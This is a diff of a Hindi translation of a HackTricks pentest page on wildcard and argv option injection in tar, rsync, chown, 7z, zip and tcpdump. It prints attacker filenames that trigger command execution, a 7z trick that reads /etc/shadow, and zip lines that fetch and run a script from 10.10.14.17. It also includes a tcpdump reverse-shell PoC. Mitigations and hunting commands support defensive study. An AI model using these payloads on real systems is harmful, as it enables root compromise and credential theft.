@@ -1,14 +1,14 @@
-# Wildcards Spare Tricks
+# <span class="translation-source-anchor" id="wildcards-spare-tricks"></span>वाइल्डकार्ड की मदद से तरकीबें
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> Wildcard (aka *glob*) **argument injection** तब होता है जब कोई privileged script `tar`, `chown`, `rsync`, `zip`, `7z`, … जैसे Unix binary को unquoted wildcard जैसे `*` के साथ चलाता है।  
-> चूँकि shell binary को चलाने से **पहले** wildcard का विस्तार करता है, इसलिए working directory में files बना सकने वाला attacker ऐसे filenames बना सकता है जो `-` से शुरू हों। इससे वे **data के बजाय options** के रूप में समझे जाते हैं और मनमाने flags या यहाँ तक कि commands भी चुपके से जोड़े जा सकते हैं।<sup>[[6]](#references)</sup>
-> इस पेज में 2023-2025 के सबसे उपयोगी primitives, हालिया research और आधुनिक detections शामिल हैं।
+> वाइल्डकार्ड (जिसे *ग्लॉब* भी कहते हैं) **आर्ग्युमेंट इंजेक्शन** तब होता है, जब कोई विशेषाधिकार-प्राप्त स्क्रिप्ट `tar`, `chown`, `rsync`, `zip`, `7z`, … जैसे Unix बाइनरी को `*` जैसे बिना उद्धरण वाले वाइल्डकार्ड के साथ चलाती है।  
+> चूँकि शेल बाइनरी को निष्पादित करने से **पहले** वाइल्डकार्ड का विस्तार करता है, कार्यशील डायरेक्टरी में फ़ाइलें बना सकने वाला हमलावर ऐसी फ़ाइलनाम बना सकता है जो `-` से शुरू हों, ताकि उन्हें **डेटा के बजाय विकल्प** के रूप में समझा जाए, जिससे मनमाने फ़्लैग या यहाँ तक कि कमांड भी प्रभावी रूप से छिपाकर दिए जा सकते हैं।<sup>[[6]](#references)</sup>
+> इस पृष्ठ में 2023–2025 के लिए सबसे उपयोगी प्रिमिटिव, हालिया शोध और आधुनिक डिटेक्शन संकलित हैं।
 
-## chown / chmod
+## <span class="translation-source-anchor" id="chown--chmod"></span>फ़ाइल स्वामी बदलना / अनुमतियाँ बदलना
 
-Wildcard से expand होने वाले option-जैसे filename का दुरुपयोग करके `--reference` flag के ज़रिए किसी reference file का **owner/group या permission bits कॉपी** किया जा सकता है।<sup>[[6]](#references)[[8]](#references)[[9]](#references)</sup>
+वाइल्डकार्ड से विस्तार होने पर विकल्प जैसे दिखने वाले फ़ाइलनाम का दुरुपयोग करके `--reference` फ़्लैग के माध्यम से **किसी संदर्भ फ़ाइल से स्वामी/समूह या अनुमति बिट कॉपी किए जा सकते हैं**।<sup>[[6]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
@@ -17,25 +17,25 @@ chmod 777 -- .drf.php
 touch -- "--reference=.drf.php"   # ← filename becomes an argument
 ```
 
-जब root बाद में कुछ इस तरह execute करता है:
+जब रूट बाद में कुछ इस तरह चलाता है:
 
 ```bash
 chown -R alice:alice *.php
 chmod -R 644 *.php
 ```
 
-विस्तारित `--reference=.drf.php` स्पष्ट owner/mode को ओवरराइड करता है, जिससे matching files को `.drf.php` से metadata मिलता है (और ऊपर दिए गए setup में, वे attacker के लिए writable हो जाती हैं)।<sup>[[6]](#references)</sup>
+विस्तारित `--reference=.drf.php` स्पष्ट स्वामी/मोड को अधिलेखित कर देता है, जिससे मेल खाने वाली फ़ाइलों को `.drf.php` से मेटाडेटा विरासत में मिलता है (और ऊपर दिए गए सेटअप में, वे हमलावर के लिए लिखने योग्य हो जाती हैं)।<sup>[[6]](#references)</sup>
 
-पूरे privileged helper की समीक्षा करें, केवल उसकी `chown` line की नहीं। Ownership बदलने से set-user-ID या set-group-ID bits हट सकते हैं; [POSIX के अनुसार privileged case का व्यवहार implementation-defined है](https://pubs.opengroup.org/onlinepubs/9699919799.2013edition/functions/chown.html)। उसी job में बाद का `chmod`, पहले चुनी गई files पर वे bits फिर से लगा सकता है, जिससे नतीजा बदल सकता है। इसे executable privilege path मानने से पहले असल command order, writable glob directory, प्रभावित file और link का व्यवहार, परिणामस्वरूप owner और mode, और set-user-ID को mount द्वारा मान्य किए जाने की पुष्टि करें। अगर helper पढ़ा नहीं जा सकता, तो ये चरण अज्ञात रहते हैं।
+पूरे विशेषाधिकार-प्राप्त हेल्पर की समीक्षा करें, सिर्फ़ उसकी `chown` वाली पंक्ति की नहीं। स्वामित्व बदलने पर set-user-ID या set-group-ID बिट हट सकते हैं; [POSIX विशेषाधिकार-प्राप्त स्थिति को इम्प्लीमेंटेशन पर निर्भर छोड़ता है](https://pubs.opengroup.org/onlinepubs/9699919799.2013edition/functions/chown.html)। उसी जॉब में बाद का `chmod` पहले चुनी गई फ़ाइलों पर उन बिट को फिर से सेट कर सकता है, जिससे नतीजा बदल जाता है। इसे निष्पादन योग्य विशेषाधिकार-प्राप्ति पथ मानने से पहले वास्तविक कमांड क्रम, लिखने योग्य ग्लॉब डायरेक्टरी, प्रभावित फ़ाइल और लिंक का व्यवहार, परिणामी स्वामी और मोड, तथा माउंट में set-user-ID लागू होता है या नहीं—इन सबकी पुष्टि करें। हेल्पर को पढ़ा न जा सके, तो ये चरण अज्ञात रहते हैं।
 
-*PoC और tool*: [`wildpwn`](https://github.com/localh0t/wildpwn) (combined attack)।<sup>[[7]](#references)</sup>
-विवरण के लिए classic DefenseCode paper भी देखें।<sup>[[6]](#references)</sup>
+*PoC और टूल*: [`wildpwn`](https://github.com/localh0t/wildpwn) (संयुक्त हमला)।<sup>[[7]](#references)</sup>
+विवरण के लिए क्लासिक DefenseCode पेपर भी देखें।<sup>[[6]](#references)</sup>
 
 ---
 
-## privileged script में GNU `cp`
+## <span class="translation-source-anchor" id="gnu-cp-in-a-privileged-script"></span>विशेषाधिकार-प्राप्त स्क्रिप्ट में GNU `cp`
 
-ऐसी root-run script की समीक्षा करें जो caller द्वारा चुनी गई working directory से bare glob का उपयोग करके copy करती हो, जैसे `cp .version * /etc/app/staged/`, और जहाँ कम privilege वाला user filenames बना सकता हो। GNU `cp`, `*` से expand हुए dash से शुरू होने वाले filename को option की तरह parse कर सकता है। इसका `--preserve=mode` option नई copy पर source के mode bits बनाए रख सकता है, और `--target-directory` copy की destination बदल सकता है। इन दोनों में से किसी भी प्रभाव की पुष्टि के लिए script की सटीक branch, destination की स्थिति, प्रभावी privilege, filesystem policy और GNU `cp` का व्यवहार जाँचना ज़रूरी है; केवल sudo rule या script का text escalation साबित नहीं करता। Operands के आगे `./` लगाने या `--` से option parsing समाप्त करने पर GNU `cp` में dash से शुरू होने वाले filename की यह व्याख्या रुक जाती है ([GNU Coreutils FAQ](https://www.gnu.org/software/coreutils/faq/coreutils-faq.html), [`cp` manual](https://www.gnu.org/software/coreutils/manual/html_node/cp-invocation.html))।
+ऐसी रूट द्वारा चलाई जाने वाली स्क्रिप्ट की समीक्षा करें जो कॉल करने वाले द्वारा चुनी गई कार्यशील डायरेक्टरी से बिना किसी उपसर्ग वाले ग्लॉब के साथ कॉपी करती हो, जैसे `cp .version * /etc/app/staged/`, जबकि कम विशेषाधिकार वाला उपयोगकर्ता वहाँ फ़ाइलनाम बना सकता हो। GNU `cp`, `*` से विस्तारित होकर आने वाले डैश से शुरू फ़ाइलनाम को विकल्प के रूप में पार्स कर सकता है। इसका `--preserve=mode` विकल्प नई कॉपी में स्रोत के मोड बिट बनाए रख सकता है, और `--target-directory` कॉपी का गंतव्य बदल सकता है। इनमें से किसी भी प्रभाव की पुष्टि के लिए स्क्रिप्ट की सटीक शाखा, गंतव्य की स्थिति, प्रभावी विशेषाधिकार, फ़ाइलसिस्टम नीति और GNU `cp` का व्यवहार जाँचना ज़रूरी है; केवल sudo नियम या स्क्रिप्ट का पाठ विशेषाधिकार-वृद्धि सिद्ध नहीं करता। ऑपरेंड के आगे `./` लगाने या `--` से विकल्प पार्सिंग समाप्त करने पर GNU `cp` में डैश से शुरू नाम की यह व्याख्या रुक जाती है ([GNU Coreutils FAQ](https://www.gnu.org/software/coreutils/faq/coreutils-faq.html), [`cp` मैनुअल](https://www.gnu.org/software/coreutils/manual/html_node/cp-invocation.html))।
 
 ---
 
@@ -43,7 +43,7 @@ chmod -R 644 *.php
 
 ### GNU tar
 
-GNU tar के **checkpoint** feature और checkpoint actions का दुरुपयोग करके मनमाने commands चलाएँ।<sup>[[10]](#references)</sup>
+GNU tar की **चेकपॉइंट** सुविधा और चेकपॉइंट क्रियाओं का दुरुपयोग करके मनमाने कमांड निष्पादित करें।<sup>[[10]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
@@ -53,38 +53,38 @@ touch -- "--checkpoint=1"
 touch -- "--checkpoint-action=exec=sh shell.sh"
 ```
 
-जब root उदाहरण के लिए `tar -czf /root/backup.tgz *` चलाता है, तो `shell.sh` root के रूप में execute होती है।<sup>[[10]](#references)</sup>
+जब रूट, उदाहरण के लिए, `tar -czf /root/backup.tgz *` चलाता है, तो `shell.sh` रूट के रूप में निष्पादित होती है।<sup>[[10]](#references)</sup>
 
-### bsdtar / macOS compressor override संबंधी सावधानी
+### <span class="translation-source-anchor" id="bsdtar--macos-compressor-override-caveat"></span>bsdtar / macOS कंप्रेसर ओवरराइड की सीमा
 
-हाल के macOS पर default `tar` (`libarchive` पर आधारित) GNU tar का `--checkpoint` interface प्रदान *नहीं* करता, लेकिन bsdtar किसी external compressor को चुनने के लिए **--use-compress-program** को document करता है।<sup>[[11]](#references)</sup>
+हाल के macOS में डिफ़ॉल्ट `tar` (`libarchive` पर आधारित) GNU tar का `--checkpoint` इंटरफ़ेस *उपलब्ध नहीं* कराता, लेकिन bsdtar बाहरी कंप्रेसर चुनने के लिए **--use-compress-program** का दस्तावेज़ देता है।<sup>[[11]](#references)</sup>
 
 ```bash
 # macOS example
 touch -- "--use-compress-program=sh"
 ```
-जब कोई privileged script `tar -cf backup.tar *` चलाती है, तो यह victim के `PATH` के ज़रिए `sh` चुनती है और bsdtar उसे compressor के रूप में शुरू करता है।<sup>[[11]](#references)</sup> यह option injection साबित करता है, लेकिन अपने-आप में arbitrary-command चलाने का भरोसेमंद तरीका नहीं है: wildcard से बना filename `/` नहीं रख सकता, और bsdtar archive data देता है, न कि attacker द्वारा चुनी गई shell command। Code execution के लिए `PATH` के ज़रिए resolve होने वाला नियंत्रित executable या कोई दूसरा argument channel भी ज़रूरी है, जिससे किसी उपयोगी program का नाम दिया जा सके।
+जब कोई विशेषाधिकार-प्राप्त स्क्रिप्ट `tar -cf backup.tar *` चलाती है, तो यह पीड़ित के `PATH` के ज़रिए `sh` चुनती है और bsdtar उसे कंप्रेसर के रूप में शुरू करता है।<sup>[[11]](#references)</sup> इससे विकल्प इंजेक्शन सिद्ध होता है, लेकिन अपने-आप में यह मनमाने कमांड चलाने का विश्वसनीय साधन नहीं है: वाइल्डकार्ड से बनी फ़ाइल के नाम में `/` नहीं हो सकता, और bsdtar संग्रह का डेटा देता है, न कि हमलावर द्वारा चुना गया शेल कमांड। कोड निष्पादन के लिए `PATH` के ज़रिए खोजे जाने वाले ऐसे निष्पादनयोग्य प्रोग्राम की भी ज़रूरत है जिसे नियंत्रित किया जा सके, या किसी अन्य आर्ग्युमेंट चैनल की जो उपयोगी प्रोग्राम का नाम दे सके।
 
 ---
 
 ## rsync
 
-`rsync` आपको `-e` और `--rsync-path` जैसे command-line flags के ज़रिए remote shell या remote binary को override करने देता है।<sup>[[12]](#references)</sup>
+`rsync` आपको `-e` और `--rsync-path` जैसे कमांड-लाइन फ़्लैग के ज़रिए रिमोट शेल या रिमोट बाइनरी को ओवरराइड करने देता है।<sup>[[12]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
 touch -- "-e sh shell.sh"        # -e <cmd> => use <cmd> instead of ssh
 ```
 
-अगर root बाद में `rsync -az * backup:/srv/` से directory archive करता है, तो injected flag remote-shell mechanism के ज़रिए shell चला सकता है।<sup>[[7]](#references)[[12]](#references)</sup>
+अगर रूट बाद में डायरेक्टरी को `rsync -az * backup:/srv/` से संग्रहित करता है, तो इंजेक्ट किया गया फ़्लैग रिमोट-शेल तंत्र के ज़रिए शेल चला सकता है।<sup>[[7]](#references)[[12]](#references)</sup>
 
-*PoC*: [`wildpwn`](https://github.com/localh0t/wildpwn) (`rsync` mode).
+*PoC*: [`wildpwn`](https://github.com/localh0t/wildpwn) (`rsync` मोड)।
 
 ---
 
 ## 7-Zip / 7z / 7za
 
-भले ही privileged script option parsing रोकने के लिए wildcard के आगे `--` जोड़ता हो, 7-Zip CLI filename के आगे `@` लगाकर **file list files** स्वीकार करता है। इसे symlink के साथ मिलाकर *arbitrary files exfiltrate* किए जा सकते हैं।<sup>[[13]](#references)</sup>
+भले ही विशेषाधिकार-प्राप्त स्क्रिप्ट वाइल्डकार्ड के आगे `--` लगाकर *रक्षात्मक* तरीका अपनाए (ताकि विकल्पों की पार्सिंग रुक जाए), 7-Zip CLI फ़ाइल नाम के आगे `@` लगाकर **फ़ाइल सूची वाली फ़ाइलें** स्वीकार करता है। इसे सिमलिंक के साथ जोड़ने पर आप *मनमानी फ़ाइलों का डेटा बाहर भेज सकते हैं*।<sup>[[13]](#references)</sup>
 
 ```bash
 # directory writable by low-priv user
@@ -93,23 +93,23 @@ ln -s /etc/shadow   root.txt      # file we want to read
 touch @root.txt                  # tells 7z to use root.txt as file list
 ```
 
-यदि root कुछ इस तरह चलाता है:
+यदि रूट कुछ ऐसा चलाता है:
 
 ```bash
 7za a /backup/`date +%F`.7z -t7z -snl -- *
 ```
 
-7-Zip `root.txt` (→ `/etc/shadow`) को फ़ाइल सूची के रूप में पढ़ने की कोशिश करेगा और रुक जाएगा, **तथा सामग्री को stderr पर प्रिंट करेगा**।<sup>[[13]](#references)</sup>
+7-Zip `root.txt` (`/etc/shadow`) को फ़ाइल सूची के रूप में पढ़ने की कोशिश करेगा और फिर रुक जाएगा, साथ ही **सामग्री को stderr पर प्रिंट करेगा**।<sup>[[13]](#references)</sup>
 
-यह `-- *` के बावजूद काम करता है, क्योंकि 7-Zip CLI positional inputs के रूप में सामान्य filenames और `@listfiles` दोनों को स्पष्ट रूप से स्वीकार करता है, इसलिए `@root.txt` जैसा शाब्दिक filename अब भी विशेष रूप से माना जाता है।<sup>[[13]](#references)</sup>
+यह `-- *` के बावजूद काम करता है, क्योंकि 7-Zip CLI सामान्य फ़ाइल नामों और `@listfiles`—दोनों को पोज़िशनल इनपुट के रूप में स्पष्ट रूप से स्वीकार करता है। इसलिए `@root.txt` जैसा अक्षरशः फ़ाइल नाम अब भी विशेष रूप से माना जाता है।<sup>[[13]](#references)</sup>
 
 ---
 
 ## zip
 
-जब कोई एप्लिकेशन user-controlled filenames को `zip` में पास करता है (या तो wildcard के ज़रिए या `--` के बिना नामों की सूची बनाकर), तो दो बेहद व्यावहारिक primitives उपलब्ध होते हैं।<sup>[[2]](#references)[[3]](#references)</sup>
+जब कोई एप्लिकेशन उपयोगकर्ता-नियंत्रित फ़ाइल नामों को `zip` तक पहुँचाता है—चाहे वाइल्डकार्ड के ज़रिए या `--` के बिना नामों की सूची बनाकर—तो दो बेहद व्यावहारिक तरीके उपलब्ध होते हैं।<sup>[[2]](#references)[[3]](#references)</sup>
 
-- टेस्ट hook के ज़रिए RCE: `-T` “टेस्ट आर्काइव” सक्षम करता है और `-TT <cmd>` tester को किसी arbitrary program से बदल देता है (लंबा रूप: `--unzip-command <cmd>`)। अगर आप `-` से शुरू होने वाले filenames inject कर सकते हैं, तो flags को अलग-अलग filenames में बाँटें, ताकि short-options parsing काम करे।<sup>[[2]](#references)[[3]](#references)</sup>
+- टेस्ट हुक के ज़रिए RCE: `-T` “आर्काइव टेस्ट” सक्षम करता है और `-TT <cmd>` परीक्षक की जगह कोई भी प्रोग्राम चलाता है (लंबा विकल्प: `--unzip-command <cmd>`)। अगर आप ऐसे फ़ाइल नाम इंजेक्ट कर सकते हैं जो `-` से शुरू होते हों, तो फ़्लैग को अलग-अलग फ़ाइल नामों में बाँटें, ताकि शॉर्ट-ऑप्शन पार्सिंग काम करे।<sup>[[2]](#references)[[3]](#references)</sup>
 
 ```bash
 # Attacker-controlled filenames (e.g., in an upload directory)
@@ -120,45 +120,45 @@ touch @root.txt                  # tells 7z to use root.txt as file list
 # zip will execute: wget 10.10.14.17 -O s.sh; bash s.sh; echo x
 ```
 
-नोट्स
-- `'-T -TT <cmd>'` जैसे एकल filename का उपयोग न करें — short options को प्रति character parse किया जाता है और यह विफल हो जाएगा। दिखाए अनुसार अलग-अलग tokens का उपयोग करें।<sup>[[3]](#references)</sup>
-- यदि app filenames से slashes हटा देता है, तो bare host/IP से fetch करें (default path `/index.html`) और `-O` से locally save करें, फिर execute करें।<sup>[[3]](#references)</sup>
-- यह समझने के लिए कि आपके tokens कैसे consume हो रहे हैं, `-sc` (processed argv दिखाएँ) या `-h2` (अधिक help) से parsing debug कर सकते हैं।<sup>[[3]](#references)</sup>
+टिप्पणियाँ
+- `'-T -TT <cmd>'` जैसा एक अकेला फ़ाइल नाम आज़माएँ ही नहीं—शॉर्ट विकल्पों को हर अक्षर के हिसाब से पार्स किया जाता है और यह विफल होगा। दिखाए गए अनुसार अलग-अलग टोकन इस्तेमाल करें।<sup>[[3]](#references)</sup>
+- अगर एप्लिकेशन फ़ाइल नामों से स्लैश हटा देता है, तो किसी साधारण होस्ट/IP से फ़ेच करें (डिफ़ॉल्ट पथ `/index.html`), `-O` से स्थानीय रूप से सेव करें, फिर उसे चलाएँ।<sup>[[3]](#references)</sup>
+- यह समझने के लिए कि आपके टोकन कैसे इस्तेमाल हो रहे हैं, `-sc` (प्रोसेस किए गए argv दिखाएँ) या `-h2` (अधिक सहायता) से पार्सिंग की जाँच करें।<sup>[[3]](#references)</sup>
 
-उदाहरण (zip 3.0 पर local behavior)।<sup>[[3]](#references)</sup>
+उदाहरण (zip 3.0 में स्थानीय व्यवहार)।<sup>[[3]](#references)</sup>
 
 ```bash
 zip test.zip -T '-TT wget 10.10.14.17/shell.sh' test.pcap    # fails to parse
 zip test.zip -T '-TT wget 10.10.14.17 -O s.sh; bash s.sh' test.pcap  # runs wget + bash
 ```
 
-- Data exfil/leak: यदि web layer `zip` stdout/stderr को echo करता है (naive wrappers में आम), तो `--help` जैसे injected flags या गलत options से होने वाली विफलताएँ HTTP response में दिखेंगी। इससे command-line injection की पुष्टि होती है और payload tuning में मदद मिलती है।<sup>[[3]](#references)</sup>
+- डेटा बाहर भेजना/लीक: यदि वेब लेयर `zip` के stdout/stderr को प्रतिध्वनित करती है (जो साधारण wrappers में आम है), तो `--help` जैसे इंजेक्ट किए गए फ़्लैग या गलत विकल्पों से हुई विफलताएँ HTTP प्रतिक्रिया में दिखाई देंगी। इससे कमांड-लाइन इंजेक्शन की पुष्टि होती है और पेलोड को बेहतर बनाने में मदद मिलती है।<sup>[[3]](#references)</sup>
 
 ---
 
-## Additional option-injection candidates
+## <span class="translation-source-anchor" id="additional-option-injection-candidates"></span>अतिरिक्त विकल्प-इंजेक्शन उम्मीदवार
 
-जब कोई privileged wrapper writable directory को wildcard के साथ expand करता है, तो इन documented option hooks को जाँचना उपयोगी है।<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+जब कोई विशेषाधिकार-प्राप्त रैपर वाइल्डकार्ड के साथ लिखने योग्य डायरेक्टरी का विस्तार करता है, तो दस्तावेज़ीकृत इन विकल्प हुक की जाँच करना उपयोगी है।<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
-| Binary | दुरुपयोग के लिए flag | प्रभाव |
+| बाइनरी | दुरुपयोग के लिए फ़्लैग | प्रभाव |
 | --- | --- | --- |
-| `flock` | `-c <cmd>` | shell को command string पास करता है |
-| `git`   | `-c core.sshCommand=<cmd>` | Git fetch/push के लिए SSH के बजाय `<cmd>` का उपयोग करता है |
-| `scp`   | `-S <program>` | वैकल्पिक SSH-compatible connection program का उपयोग करता है |
+| `flock` | `-c <cmd>` | शेल को कमांड स्ट्रिंग पास करें |
+| `git`   | `-c core.sshCommand=<cmd>` | Git फ़ेच/पुश के लिए SSH के बजाय `<cmd>` का उपयोग करें |
+| `scp`   | `-S <program>` | वैकल्पिक SSH-संगत कनेक्शन प्रोग्राम का उपयोग करें |
 
-ये primitives, *tar/rsync/zip* जैसे पारंपरिक तरीकों से आगे भी उपयोगी जाँच हैं।
+ये प्रिमिटिव *tar/rsync/zip* जैसे पुराने विकल्पों से आगे की जाँच के लिए उपयोगी हैं।
 
 ---
 
-## Vulnerable wrappers और jobs की तलाश
+## <span class="translation-source-anchor" id="hunting-vulnerable-wrappers-and-jobs"></span>कमज़ोर रैपर और जॉब ढूँढ़ना
 
-हाल के case studies और detection guidance से पता चलता है कि wildcard/argv injection अब सिर्फ **cron + tar** की समस्या नहीं है।<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup> यही bug class बार-बार इनमें दिखाई देती है:
+हाल के केस स्टडी और पहचान संबंधी मार्गदर्शन से पता चलता है कि वाइल्डकार्ड/argv इंजेक्शन अब केवल **cron + tar** की समस्या नहीं है।<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup> यही बग श्रेणी बार-बार यहाँ दिखाई देती है:
 
-- web features, जो attacker-controlled upload directories से "सब कुछ zip/tar के रूप में download" करते हैं
-- vendor/appliance के debug shells, जो attacker-controlled filename/filter fields वाला **tcpdump** wrapper उपलब्ध कराते हैं
-- backup या rotation jobs, जो writable directories पर `tar`, `rsync`, `7z`, `zip`, `chown` या `chmod` चलाते हैं
+- वेब सुविधाएँ जो हमलावर-नियंत्रित अपलोड डायरेक्टरी से “सब कुछ zip/tar के रूप में डाउनलोड” करती हैं
+- वेंडर/एप्लायंस की डिबग शेल, जो हमलावर-नियंत्रित फ़ाइलनाम/फ़िल्टर फ़ील्ड वाला **tcpdump** रैपर उपलब्ध कराती हैं
+- बैकअप या रोटेशन जॉब, जो लिखने योग्य डायरेक्टरी पर `tar`, `rsync`, `7z`, `zip`, `chown` या `chmod` चलाती हैं
 
-उपयोगी triage commands (`pspy` invocation में इसके documented process/file-event और interval flags का उपयोग किया गया है)।<sup>[[14]](#references)</sup>
+उपयोगी शुरुआती जाँच के कमांड (`pspy` आह्वान में उसके दस्तावेज़ीकृत प्रोसेस/फ़ाइल-इवेंट और अंतराल फ़्लैग इस्तेमाल होते हैं)।<sup>[[14]](#references)</sup>
 
 ```bash
 # Hunt for interesting binaries fed with globs or positional user data
@@ -174,24 +174,24 @@ sudo -l
 rg -n 'tcpdump|zip|tar|rsync' /etc/sudoers /etc/sudoers.d 2>/dev/null
 ```
 
-त्वरित heuristics:
+त्वरित अनुमान:
 
-- `-- *` कई GNU tools के लिए अच्छा fix है, लेकिन `7z`/`7za` के लिए **नहीं**, क्योंकि `@listfiles` को अलग से parse किया जाता है।<sup>[[13]](#references)</sup>
-- `zip` के लिए ऐसे wrappers खोजें जो user-controlled filenames को सीधे enumerate करते हैं; short-option splitting (`-T` + `-TT <cmd>`) shell glob के बिना भी काम करता है।<sup>[[2]](#references)[[3]](#references)</sup>
-- `tcpdump` के लिए, उन wrappers पर विशेष ध्यान दें जो आपको **output file names**, **rotation settings** या **capture-file replay** arguments नियंत्रित करने देते हैं।<sup>[[18]](#references)</sup>
+- कई GNU टूल के लिए `-- *` एक अच्छा समाधान है, लेकिन `7z`/`7za` के लिए **नहीं** , क्योंकि `@listfiles` को अलग से पार्स किया जाता है।<sup>[[13]](#references)</sup>
+- `zip` के लिए ऐसे रैपर देखें जो उपयोगकर्ता-नियंत्रित फ़ाइलनामों की सीधे सूची बनाते हैं; छोटा-विकल्प विभाजन (`-T` + `-TT <cmd>`) शेल ग्लोब के बिना भी काम करता है।<sup>[[2]](#references)[[3]](#references)</sup>
+- `tcpdump` के लिए उन रैपरों पर विशेष ध्यान दें जिनमें आप **आउटपुट फ़ाइल नाम**, **रोटेशन सेटिंग** या **कैप्चर-फ़ाइल रीप्ले** आर्ग्युमेंट नियंत्रित कर सकते हैं।<sup>[[18]](#references)</sup>
 
 ---
 
-## tcpdump rotation hooks (-G/-W/-z): wrappers में argv injection के ज़रिए RCE
+## <span class="translation-source-anchor" id="tcpdump-rotation-hooks--g-w-z-rce-via-argv-injection-in-wrappers"></span>tcpdump रोटेशन हुक (-G/-W/-z): रैपर में argv इंजेक्शन के ज़रिए RCE
 
-जब कोई restricted shell या vendor wrapper, strict quoting/validation के बिना user-controlled fields (जैसे "file name" parameter) को जोड़कर `tcpdump` command line बनाता है, तो आप अतिरिक्त `tcpdump` flags छिपाकर भेज सकते हैं। `-G` (time-based rotation), `-W` (फाइलों की संख्या सीमित करना) और `-z <cmd>` (post-rotate command) का संयोजन, `tcpdump` चलाने वाले user (अक्सर appliances पर root) के रूप में arbitrary command execution देता है।<sup>[[1]](#references)[[4]](#references)[[18]](#references)</sup>
+जब कोई प्रतिबंधित शेल या वेंडर रैपर, उपयोगकर्ता-नियंत्रित फ़ील्ड (जैसे “फ़ाइल नाम” पैरामीटर) जोड़कर `tcpdump` कमांड लाइन बनाता है और सख़्त कोटिंग/मान्यकरण नहीं करता, तो आप अतिरिक्त `tcpdump` फ़्लैग छिपाकर भेज सकते हैं। `-G` (समय-आधारित रोटेशन), `-W` (फ़ाइलों की संख्या सीमित करना) और `-z <cmd>` (रोटेशन के बाद चलने वाला कमांड) का संयोजन, tcpdump चलाने वाले उपयोगकर्ता के रूप में मनमाने कमांड निष्पादित करने देता है (एप्लायंस पर अक्सर root)।<sup>[[1]](#references)[[4]](#references)[[18]](#references)</sup>
 
-पूर्वापेक्षाएँ:
+Preconditions:
 
-- आप `tcpdump` को दिए गए `argv` को प्रभावित कर सकते हैं (जैसे, `/debug/tcpdump --filter=... --file-name=<HERE>` जैसे wrapper के ज़रिए)।<sup>[[4]](#references)[[18]](#references)</sup>
-- Wrapper, file name field में spaces या `-` से शुरू होने वाले tokens को sanitize नहीं करता।<sup>[[4]](#references)</sup>
+- आप `argv` को पास किए गए `tcpdump` को प्रभावित कर सकते हैं (उदाहरण के लिए, `/debug/tcpdump --filter=... --file-name=<HERE>` जैसे रैपर के ज़रिए)।<sup>[[4]](#references)[[18]](#references)</sup>
+- रैपर फ़ाइल नाम फ़ील्ड में रिक्त स्थान या `-` से शुरू होने वाले टोकन को साफ़ नहीं करता।<sup>[[4]](#references)</sup>
 
-पारंपरिक PoC (एक writable path से reverse shell script चलाता है)।<sup>[[4]](#references)[[18]](#references)</sup>
+क्लासिक PoC (लिखने योग्य पथ से रिवर्स शेल स्क्रिप्ट चलाता है)।<sup>[[4]](#references)[[18]](#references)</sup>
 
 ```sh
 # Reverse shell payload saved on the device (e.g., USB, tmpfs)
@@ -211,32 +211,32 @@ nc -6 -lvnp 4444 &
 printf x | nc -u -6 [victim_ipv6] 1234
 ```
 
-विवरण:
+Details:
 
-- `-G 1` हर सेकंड rotate करता है, और `-W 1` एक rotated file के बाद रुक जाता है; rotation से पहले capture को matching packet मिलना ज़रूरी है।<sup>[[18]](#references)</sup>
-- `-z <cmd>` हर rotation के बाद post-rotate command एक बार चलाता है और बंद savefile path को argument के रूप में पास करता है; सुनिश्चित करें कि script/interpreter का argument handling आपके payload से मेल खाता हो।<sup>[[18]](#references)</sup>
+- `-G 1` हर सेकंड रोटेट करता है, और `-W 1` एक रोटेट की गई फ़ाइल के बाद रुक जाता है; रोटेशन से पहले कैप्चर को एक मेल खाता पैकेट मिलना चाहिए।<sup>[[18]](#references)</sup>
+- `-z <cmd>` हर रोटेशन पर पोस्ट-रोटेट कमांड एक बार चलाता है और बंद की गई savefile का पथ आर्ग्युमेंट के रूप में देता है; सुनिश्चित करें कि स्क्रिप्ट/इंटरप्रेटर के आर्ग्युमेंट का प्रबंधन आपके पेलोड से मेल खाता हो।<sup>[[18]](#references)</sup>
 
-बिना removable media वाले विकल्प:
+हटाने योग्य मीडिया के बिना वाले विकल्प:
 
-- अगर आपके पास files लिखने का कोई अन्य primitive है (उदाहरण के लिए, एक अलग command wrapper जो output redirection की अनुमति देता हो), तो अपनी script को किसी ज्ञात path पर रखें और `-z /path/script.sh` trigger करें; ज़रूरत पड़ने पर script से `/bin/sh` चलवाएँ।<sup>[[18]](#references)</sup>
-- अगर कोई vendor wrapper आपको rotated path चुनने देता है, तो उस path control का audit केवल ऐसे post-rotate command के साथ करें जो उसके savefile argument को interpret करता हो; केवल path control से file contents execute नहीं होते।<sup>[[18]](#references)</sup>
+- यदि आपके पास फ़ाइलें लिखने का कोई अन्य प्रिमिटिव है (जैसे, एक अलग कमांड रैपर जो आउटपुट रीडायरेक्शन की अनुमति देता है), तो अपनी स्क्रिप्ट किसी ज्ञात पथ पर रखें और `-z /path/script.sh` ट्रिगर करें; ज़रूरत पड़ने पर स्क्रिप्ट से ही `/bin/sh` चलवाएँ।<sup>[[18]](#references)</sup>
+- यदि कोई विक्रेता रैपर आपको रोटेट किए गए पथ को चुनने देता है, तो उस पथ-नियंत्रण का ऑडिट केवल ऐसे पोस्ट-रोटेट कमांड के साथ करें जो अपने savefile आर्ग्युमेंट को इंटरप्रेट करता हो; सिर्फ़ पथ-नियंत्रण से फ़ाइल की सामग्री नहीं चलती।<sup>[[18]](#references)</sup>
 
 ---
 
-## sudoers: wildcards/additional args के साथ tcpdump → arbitrary write/read और root
+## <span class="translation-source-anchor" id="sudoers-tcpdump-with-wildcardsadditional-args--arbitrary-writeread-and-root"></span>sudoers: वाइल्डकार्ड/अतिरिक्त आर्ग्युमेंट के साथ tcpdump → मनमाना लेखन/पठन और रूट
 
-sudoers anti-pattern का उदाहरण:<sup>[[3]](#references)</sup>
+sudoers का एंटी-पैटर्न उदाहरण:<sup>[[3]](#references)</sup>
 
 ```text
 (ALL : ALL) NOPASSWD: /usr/bin/tcpdump -c10 -w/var/cache/captures/*/<GUID-PATTERN> -F/var/cache/captures/filter.<GUID-PATTERN>
 ```
 
